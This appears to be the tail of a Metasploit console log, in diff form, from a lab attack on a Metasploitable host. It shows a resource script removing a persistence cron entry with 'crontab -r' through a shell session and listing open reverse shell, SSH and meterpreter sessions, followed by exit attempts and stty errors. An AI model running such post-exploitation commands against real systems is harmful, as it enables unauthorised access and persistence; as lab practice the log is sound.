+resource (/tmp/p4.rc)> echo === cleanup of the cron entry ===
+[*] exec: echo === cleanup of the cron entry ===
+
+=== cleanup of the cron entry ===
+resource (/tmp/p4.rc)> sessions -i 2 -c "crontab -r; echo cron_removed"
+[*] Running 'crontab -r; echo cron_removed' on shell session 2 (192.168.175.135)
+
+resource (/tmp/p4.rc)> echo === sessions at the end ===
+[*] exec: echo === sessions at the end ===
+
+=== sessions at the end ===
+resource (/tmp/p4.rc)> sessions -l
+
+Active sessions
+===============
+
+  Id  Name  Type                   Information                            Connection
+  --  ----  ----                   -----------                            ----------
+  1         shell cmd/unix                                                192.168.175.131:4444 -> 192.168.175.135:39467 (192.168.175.135)
+  2         shell linux            SSH msfadmin @ 192.168.175.135:22      192.168.175.131:43569 -> 192.168.175.135:22 (192.168.175.135)
+  3         meterpreter x86/linux  msfadmin @ metasploitable.localdomain  192.168.175.131:4444 -> 192.168.175.135:59381 (192.168.175.135)
+
+resource (/tmp/p4.rc)> echo === END PART 4 ===
+[*] exec: echo === END PART 4 ===
+
+=== END PART 4 ===
+resource (/tmp/p4.rc)> spool off
+[*] Spooling is now disabled
+resource (/tmp/p4.rc)> exit
+[*] You have active sessions open, to exit anyway type "exit -y"
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+[4mmsf[0m exploit([1m[31mmulti/handler[0m) [0m> stty: 'standard input': Inappropriate ioctl for device
+[*] You have active sessions open, to exit anyway type "exit -y"
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+[4mmsf[0m exploit([1m[31mmulti/handler[0m) [0m> stty: 'standard input': Inappropriate ioctl for device
